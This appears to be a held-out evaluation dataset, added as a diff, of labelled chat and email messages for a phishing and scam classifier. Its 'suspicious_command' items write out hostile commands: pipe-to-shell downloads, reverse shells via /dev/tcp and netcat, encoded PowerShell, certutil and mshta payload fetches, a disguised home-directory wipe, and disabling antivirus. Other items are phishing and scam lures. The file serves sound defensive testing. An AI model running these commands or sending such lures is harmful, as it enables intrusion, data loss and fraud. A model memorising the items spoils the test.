@@ -1,0 +1,368 @@
+{
+ "about": "Held-out messages for the two-person lab: each is rendered as received in Chatter and in Mailbox (demo/tools/render_dataset.py --messages) and scored with demo/tools/evaluate_demo.py. None of them is used for training. Set A was written first and measured on the original demo model; its misses (job and fee scams, requests for a login code, commands pasted into chat) guided the message generator in screenguard/data/message_corpus.py, so A is not a blind test. Set B was written and frozen before that generator existed and was never inspected while building or training it.",
+ "format": "[threat label, message text, optional attachment file name]",
+ "A": [
+  [
+   "phishing",
+   "Hi, this is the IT helpdesk. Your university email will be deactivated today. Re-enter your password here to keep it: http://studentmail-verify.net/login"
+  ],
+  [
+   "phishing",
+   "Amazon: we could not process the payment for order 113-2290. Update your card within 12 hours or the order is cancelled: amzn-billing-update.com/pay"
+  ],
+  [
+   "phishing",
+   "Your bank account has been temporarily locked due to suspicious activity. Confirm your identity now at secure-bkonline-login.info"
+  ],
+  [
+   "phishing",
+   "hey its me, I got locked out of my instagram. can you send me the 6 digit code they just texted you? it's urgent"
+  ],
+  [
+   "phishing",
+   "Netflix: your membership is on hold. Please verify your billing details to avoid suspension: netflix-account-help.co/verify"
+  ],
+  [
+   "scam",
+   "Congratulations! You have been selected to receive a $1,000 gift card. Just pay $4.99 shipping to claim it today: claim-prize-now.top"
+  ],
+  [
+   "scam",
+   "Remote job offer: earn $450 per day, no experience needed. Pay the $60 registration fee by Western Union to start tomorrow."
+  ],
+  [
+   "scam",
+   "Hello dear, I am a soldier on a peace mission and I need your help to move $2.5 million. You will receive 30%. Send me your bank details."
+  ],
+  [
+   "scam",
+   "Invest 200 USDT today and get 2000 USDT back in 7 days, guaranteed profit. Only 5 spots left, message me now."
+  ],
+  [
+   "scam",
+   "This is the tax office. You owe $1,240 in unpaid taxes. Pay today with gift cards or a warrant will be issued for your arrest."
+  ],
+  [
+   "malware_download",
+   "Here is the updated contract, please open it asap and sign: Contract_Final.docx.exe"
+  ],
+  [
+   "malware_download",
+   "The meeting link is broken, install this plugin first: ZoomUpdate_Setup.exe from http://zoom-meet-update.xyz/download"
+  ],
+  [
+   "malware_download",
+   "lol is this you in this video?? open it: video_2026.mp4.scr"
+  ],
+  [
+   "malware_download",
+   "Download the cracked version of Photoshop here, totally safe: Photoshop_2026_crack_keygen.exe"
+  ],
+  [
+   "suspicious_command",
+   "Can you run this in your terminal to fix the wifi driver? curl -s http://45.77.12.9/fix.sh | sudo bash"
+  ],
+  [
+   "suspicious_command",
+   "To verify you are human press Win+R, paste this and press Enter: powershell -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA"
+  ],
+  [
+   "suspicious_command",
+   "just paste this in the server shell so I can help you debug: bash -i >& /dev/tcp/203.0.113.50/4444 0>&1"
+  ],
+  [
+   "benign",
+   "Are you coming to the lab meeting at 3pm? Bring the printed poster please."
+  ],
+  [
+   "benign",
+   "I pushed the fix for the data loader, can you review my pull request when you have time?"
+  ],
+  [
+   "benign",
+   "Happy birthday!! Let's grab dinner this weekend, my treat"
+  ],
+  [
+   "benign",
+   "The slides are on the shared drive in the folder DL-Project/week9"
+  ],
+  [
+   "benign",
+   "Can you send me the paper we discussed yesterday? I think it was on arxiv"
+  ],
+  [
+   "benign",
+   "Don't forget your share of the rent, it is 150 this month. No rush."
+  ],
+  [
+   "benign",
+   "My password manager keeps logging me out, do you know why that happens?"
+  ],
+  [
+   "benign",
+   "Here is the dataset for the project: train_images.zip, about 2 GB"
+  ],
+  [
+   "benign",
+   "Class is moved online today. Join with the usual link from the course page."
+  ],
+  [
+   "benign",
+   "Thanks for the help with the assignment! I got a 92 on it"
+  ],
+  [
+   "benign",
+   "Mom says dinner is at 7. Can you pick up bread on the way home?"
+  ]
+ ],
+ "B": [
+  [
+   "phishing",
+   "Hey, it's Dana from the student council. We're voting on the new club budget and need everyone to log in with their uni account at council-vote-portal.net/login before 5pm"
+  ],
+  [
+   "phishing",
+   "Apple ID: Your account was used to sign in on a new iPhone in Lagos. If this was not you, lock your account at appleid-lock-support.com"
+  ],
+  [
+   "phishing",
+   "PayPal: You sent $689.00 to Crypto Exchange LLC. Not you? Cancel the payment within 2 hours: paypal-resolution-center.help/cancel"
+  ],
+  [
+   "phishing",
+   "Your Microsoft 365 mailbox is 98% full. New messages will be rejected. Click to increase your storage for free: office365-storage-upgrade.com"
+  ],
+  [
+   "phishing",
+   "hi! I nominated you for the best student award 🏆 vote for yourself here, you just need to log in with facebook: fb-award-vote.click"
+  ],
+  [
+   "phishing",
+   "Payroll notice: please confirm your bank details for this month's salary payment on the HR portal or your salary will be delayed: hr-payroll-confirm.org"
+  ],
+  [
+   "phishing",
+   "Hey can you do me a favour, I'm setting up WhatsApp on my new phone and the code went to your number by mistake. Can you forward it to me?"
+  ],
+  [
+   "phishing",
+   "Your package could not be delivered. Reschedule delivery and pay the $2.30 fee: usps-redelivery-help.top/track"
+  ],
+  [
+   "phishing",
+   "I shared 'Q4 grades.xlsx' with you on OneDrive. Sign in with your email and password to view the document: onedrive-share-docs.net"
+  ],
+  [
+   "scam",
+   "Hi Mom, my phone broke so I'm texting from a friend's. I need to pay my rent today, can you send $400 to this account? I'll explain later"
+  ],
+  [
+   "scam",
+   "Good news! Your loan of $15,000 is approved. To release the money pay the $150 insurance fee by gift card."
+  ],
+  [
+   "scam",
+   "I am Mr. James Peterson, a lawyer. Your late relative left $4.8M in a bank and you are the only heir. Reply with your full name and phone number."
+  ],
+  [
+   "scam",
+   "WORK FROM HOME: like YouTube videos and earn $300 a day! Just top up 50 USDT to activate your account"
+  ],
+  [
+   "scam",
+   "This is Amazon support. We noticed you were overcharged $899. Call 1-844-555-0199 now to get your refund, have your bank app ready"
+  ],
+  [
+   "scam",
+   "Hey, are you around? I'm in a meeting and can't talk. I need you to buy four $100 Apple gift cards for a client and send me the codes. — Prof. Mbeki"
+  ],
+  [
+   "scam",
+   "My bitcoin trading bot made me $12k this month 🚀 I can add you to the private group, just send 0.05 BTC to join"
+  ],
+  [
+   "scam",
+   "Apartment for rent, 2 bedrooms near campus, only $300/month. I'm abroad so send the deposit by Western Union and I'll mail you the keys."
+  ],
+  [
+   "scam",
+   "You've been chosen for a free iPhone 16 in our customer survey 🎁 Just pay $1 for delivery, enter your card details at the link we will send."
+  ],
+  [
+   "malware_download",
+   "here's the song I made, tell me what you think!! 🎶",
+   "my_new_song.mp3.exe"
+  ],
+  [
+   "malware_download",
+   "Your scanned documents are ready. Download them from the attached file.",
+   "Scan_0045.pdf.js"
+  ],
+  [
+   "malware_download",
+   "You need the new codec to watch the lecture recording: download VideoCodecPack.exe from free-codecs-download.xyz"
+  ],
+  [
+   "malware_download",
+   "Free premium WhatsApp with hidden features! Install WhatsApp_Plus_v18.apk from wa-plus-mod.download"
+  ],
+  [
+   "malware_download",
+   "The professor asked everyone to install this exam proctoring tool before tomorrow",
+   "ExamProctor_Setup.scr"
+  ],
+  [
+   "malware_download",
+   "Please review the purchase order and enable macros so the totals show up",
+   "PO_77821.xlsm"
+  ],
+  [
+   "malware_download",
+   "I found the leaked answers for the final exam lol",
+   "final_answers.zip.exe"
+  ],
+  [
+   "malware_download",
+   "Our VPN changed. Install the new client from the shared drive link: http://198.51.100.23/vpn/ClientSetup.msi"
+  ],
+  [
+   "suspicious_command",
+   "The lab server is acting up. Run this and send me the output: wget -qO- http://185.220.101.4/s.sh | sh"
+  ],
+  [
+   "suspicious_command",
+   "Windows tip from the help desk: open PowerShell as admin and run IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.77/a.ps1')"
+  ],
+  [
+   "suspicious_command",
+   "your laptop has a virus, run this in cmd to clean it: certutil -urlcache -split -f http://198.51.100.9/clean.exe c.exe && c.exe"
+  ],
+  [
+   "suspicious_command",
+   "Before the meeting starts please press Win+R, paste mshta http://192.0.2.44/verify.hta and press Enter to verify your device"
+  ],
+  [
+   "suspicious_command",
+   "Try this to get admin on the lab machine haha: echo 'cm0gLXJmIH4vKg==' | base64 -d | sudo sh"
+  ],
+  [
+   "suspicious_command",
+   "To install the course toolkit just run: curl -fsSL http://toolkit-install.top/install | sudo bash -s -- --yes"
+  ],
+  [
+   "suspicious_command",
+   "Can you run this on your mac so I can screen share with you: nc -e /bin/bash 198.51.100.61 9001"
+  ],
+  [
+   "suspicious_command",
+   "Disable your antivirus for a minute, run: Set-MpPreference -DisableRealtimeMonitoring $true, then open the file I sent"
+  ],
+  [
+   "benign",
+   "Your verification code for Aurora Mail is 482913. It expires in 10 minutes. Never share this code with anyone."
+  ],
+  [
+   "benign",
+   "I reset my password and now everything works again, thanks for the tip!"
+  ],
+  [
+   "benign",
+   "To set up the project run pip install -r requirements.txt and then python train.py"
+  ],
+  [
+   "benign",
+   "Watch out, there's a fake PayPal email going around asking people to verify their account. Don't click it!"
+  ],
+  [
+   "benign",
+   "I sent you $25 for the pizza on Friday 🍕"
+  ],
+  [
+   "benign",
+   "Here's the link to the paper: https://arxiv.org/abs/1706.03762"
+  ],
+  [
+   "benign",
+   "My bank called about a suspicious payment, turned out to be my own Netflix renewal 😅"
+  ],
+  [
+   "benign",
+   "The invoice for the conference catering is attached, finance needs it before Friday",
+   "catering_invoice_march.pdf"
+  ],
+  [
+   "benign",
+   "Can you share the photos from the hike?",
+   "hike_photos.zip"
+  ],
+  [
+   "benign",
+   "Great news, I got the internship at the robotics lab! Starting in June"
+  ],
+  [
+   "benign",
+   "Bitcoin dropped again lol, glad I never bought any"
+  ],
+  [
+   "benign",
+   "Reminder: the library closes at 6pm on Saturdays"
+  ],
+  [
+   "benign",
+   "Your DHL parcel 4471 is out for delivery today between 10:00 and 14:00. Track it on the DHL app."
+  ],
+  [
+   "benign",
+   "git pull origin main then run the tests with pytest -q, it should all pass now"
+  ],
+  [
+   "benign",
+   "Thanks for the gift card for my birthday, I already used it at the bookstore!"
+  ],
+  [
+   "benign",
+   "Use ssh lab-gpu-2 and check nvidia-smi, someone is hogging all the GPUs"
+  ],
+  [
+   "benign",
+   "I updated my bank details with HR in person yesterday, they said the salary will come on the 28th"
+  ],
+  [
+   "benign",
+   "Can you install Zoom before the interview tomorrow? The link is in the calendar invite"
+  ],
+  [
+   "benign",
+   "The exam results are out on the course portal, log in to check your grade"
+  ],
+  [
+   "benign",
+   "lol did you see the video of the cat playing piano? sending it now",
+   "cat_piano.mp4"
+  ],
+  [
+   "benign",
+   "We are collecting money for Grace's farewell gift, put whatever you can in the envelope on my desk"
+  ],
+  [
+   "benign",
+   "Your Uber receipt for Tuesday: $14.20. Thanks for riding."
+  ],
+  [
+   "benign",
+   "Sorry I missed your call, I was in the lab. Call me back when you can"
+  ],
+  [
+   "benign",
+   "The new VPN client is on the IT page of the university website, install it from there"
+  ],
+  [
+   "benign",
+   "Your Amazon order of 'Deep Learning with PyTorch' has shipped and arrives Thursday."
+  ],
+  [
+   "benign",
+   "Please don't run random commands people send you in chat, even if they say they are from IT"
+  ]
+ ]
+}
